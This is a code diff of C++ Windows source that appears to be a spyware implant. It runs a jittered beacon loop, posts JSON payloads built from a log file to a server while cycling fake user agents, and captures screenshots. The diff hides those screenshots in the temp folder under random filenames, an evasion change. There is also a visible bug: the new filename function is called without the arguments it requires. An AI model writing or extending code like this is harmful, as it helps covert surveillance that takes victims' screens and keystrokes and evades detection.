@@ -44,6 +44,21 @@ std::vector<BYTE> getRawBytes(const std::string& filePath) {
     return buffer;
 }
 
+std::wstring genRandomFilename(size_t length, const std::wstring& ext) {
+    const std::wstring chars = L"0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz";
+
+    std::random_device rd;
+    std::mt19937 generator(rd());
+    std::uniform_int_distribution<> dist(0, chars.size() - 1);
+
+    std::wstring filename;
+    filename.reserve(length + ext.size());
+    for (size_t i = 0; i < length; ++i) {
+        filename += chars[dist(generator)];
+    }    
+
+    return filename + ext;
+}
 
 bool SendJsonPost(const std::wstring& host, INTERNET_PORT port, const std::wstring& endpoint, const std::string& jsonPayload, bool useHttps) {
     // Add multiple fake user agents to randomly choose from: Mozilla/5.0 ...
@@ -121,6 +136,15 @@ bool SendJsonPost(const std::wstring& host, INTERNET_PORT port, const std::wstri
 
 void beaconLoop(std::string logPath) {
     std::srand(static_cast<unsigned int>(std::time(nullptr)));
+
+    std::wstring tempPath(MAX_PATH + 1, L'\0');
+    DWORD len = GetTempPath2W(static_cast<DWORD>(tempPath.size()), tempPath.data());
+    if (len == 0) {
+        std::cerr << "GetTempPath2W failed" << std::endl;
+        return;
+    }
+
+
     while (true) {
         std::cout << "beaconLoop() reached" << std::endl;
         int jitter = 100 + rand() % 50; // 10 - 15 seconds jitter
@@ -128,7 +152,12 @@ void beaconLoop(std::string logPath) {
         for (int i = 0; i < jitter; i++) {
             std::this_thread::sleep_for(std::chrono::milliseconds(100));
         }
-        SaveScreenToPNG(L"OMG.png");
+
+        std::wstring randomFilename = genRandomFilename();
+        std::wstring screenshotPath = tempPath + randomFilename;
+
+        SaveScreenToPNG(screenshotPath.data());
+
         std::string payloadToSend = txt2json(logPath);
         /*
         std::string debugPayload = R"(
